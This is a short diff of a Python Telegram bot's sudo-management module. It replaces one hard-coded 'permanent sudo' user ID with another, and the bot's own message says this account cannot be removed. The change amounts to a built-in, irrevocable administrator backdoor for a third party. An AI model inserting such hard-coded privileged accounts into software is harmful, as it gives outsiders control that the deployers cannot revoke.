@@ -17,7 +17,7 @@ from config import BANNED_USERS, OWNER_ID
 # ─────────────────────────────────────
 # Permanent sudo ID
 # ─────────────────────────────────────
-PERMANENT_SUDO = 8348780693  # JinWoonHwi
+PERMANENT_SUDO = 8487018201  # ʀ ᴜ ʙ ᴇ ꜱ ʜ
 SUDOERS.add(PERMANENT_SUDO)
 
 # ─────────────────────────────────────
@@ -162,3 +162,4 @@ async def del_all_sudo(client, message: Message, _):
             removed_count += 1
 
     await message.reply_text(f"✅ Removed {removed_count} users from sudo list.\n❌ Permanent sudo cannot be removed.")
+
